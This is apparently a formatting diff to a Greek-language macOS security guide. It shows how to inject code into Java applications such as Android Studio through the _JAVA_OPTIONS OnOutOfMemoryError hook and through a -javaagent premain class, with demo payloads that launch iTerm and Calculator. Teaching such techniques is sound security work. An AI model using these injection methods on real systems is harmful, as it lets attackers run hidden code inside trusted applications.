@@ -33,51 +33,51 @@ export _JAVA_OPTIONS='-Xms2m -Xmx5m -XX:OnOutOfMemoryError="/tmp/payload.sh"'
 // clang -fobjc-arc -framework Foundation invoker.m -o invoker
 
 int main(int argc, const char * argv[]) {
-@autoreleasepool {
-// Specify the file path and content
-NSString *filePath = @"/tmp/payload.sh";
-NSString *content = @"#!/bin/bash\n/Applications/iTerm.app/Contents/MacOS/iTerm2";
+    @autoreleasepool {
+        // Specify the file path and content
+        NSString *filePath = @"/tmp/payload.sh";
+        NSString *content = @"#!/bin/bash\n/Applications/iTerm.app/Contents/MacOS/iTerm2";
 
-NSError *error = nil;
+        NSError *error = nil;
 
-// Write content to the file
-BOOL success = [content writeToFile:filePath
-atomically:YES
-encoding:NSUTF8StringEncoding
-error:&error];
+        // Write content to the file
+        BOOL success = [content writeToFile:filePath
+                                 atomically:YES
+                                   encoding:NSUTF8StringEncoding
+                                      error:&error];
 
-if (!success) {
-NSLog(@"Error writing file at %@\n%@", filePath, [error localizedDescription]);
-return 1;
-}
+        if (!success) {
+            NSLog(@"Error writing file at %@\n%@", filePath, [error localizedDescription]);
+            return 1;
+        }
 
-NSLog(@"File written successfully to %@", filePath);
+        NSLog(@"File written successfully to %@", filePath);
 
-// Create a new task
-NSTask *task = [[NSTask alloc] init];
+        // Create a new task
+        NSTask *task = [[NSTask alloc] init];
 
-/// Set the task's launch path to use the 'open' command
-[task setLaunchPath:@"/usr/bin/open"];
+        /// Set the task's launch path to use the 'open' command
+        [task setLaunchPath:@"/usr/bin/open"];
 
-// Arguments for the 'open' command, specifying the path to Android Studio
-[task setArguments:@[@"/Applications/Android Studio.app"]];
+        // Arguments for the 'open' command, specifying the path to Android Studio
+        [task setArguments:@[@"/Applications/Android Studio.app"]];
 
-// Define custom environment variables
-NSDictionary *customEnvironment = @{
-@"_JAVA_OPTIONS": @"-Xms2m -Xmx5m -XX:OnOutOfMemoryError=/tmp/payload.sh"
-};
+        // Define custom environment variables
+        NSDictionary *customEnvironment = @{
+            @"_JAVA_OPTIONS": @"-Xms2m -Xmx5m -XX:OnOutOfMemoryError=/tmp/payload.sh"
+        };
 
-// Get the current environment and merge it with custom variables
-NSMutableDictionary *environment = [NSMutableDictionary dictionaryWithDictionary:[[NSProcessInfo processInfo] environment]];
-[environment addEntriesFromDictionary:customEnvironment];
+        // Get the current environment and merge it with custom variables
+        NSMutableDictionary *environment = [NSMutableDictionary dictionaryWithDictionary:[[NSProcessInfo processInfo] environment]];
+        [environment addEntriesFromDictionary:customEnvironment];
 
-// Set the task's environment
-[task setEnvironment:environment];
+        // Set the task's environment
+        [task setEnvironment:environment];
 
-// Launch the task
-[task launch];
-}
-return 0;
+        // Launch the task
+        [task launch];
+    }
+    return 0;
 }
 ```
 Ωστόσο, αυτή η τεχνική προκαλεί σφάλμα στην εφαρμογή που εκτελείται. Μια πιο stealthy εναλλακτική είναι να δημιουργήσετε ένα Java agent και να χρησιμοποιήσετε το `-javaagent`:<sup>[[2]](#references)</sup>
@@ -104,15 +104,15 @@ import java.io.*;
 import java.lang.instrument.*;
 
 public class Agent {
-public static void premain(String args, Instrumentation inst) {
-try {
-String[] commands = new String[] { "/usr/bin/open", "-a", "Calculator" };
-Runtime.getRuntime().exec(commands);
-}
-catch (Exception err) {
-err.printStackTrace();
-}
-}
+  public static void premain(String args, Instrumentation inst) {
+    try {
+      String[] commands = new String[] { "/usr/bin/open", "-a", "Calculator" };
+      Runtime.getRuntime().exec(commands);
+    }
+    catch (Exception err) {
+      err.printStackTrace();
+    }
+  }
 }
 ```
 Για να κάνετε compile το agent, εκτελέστε:
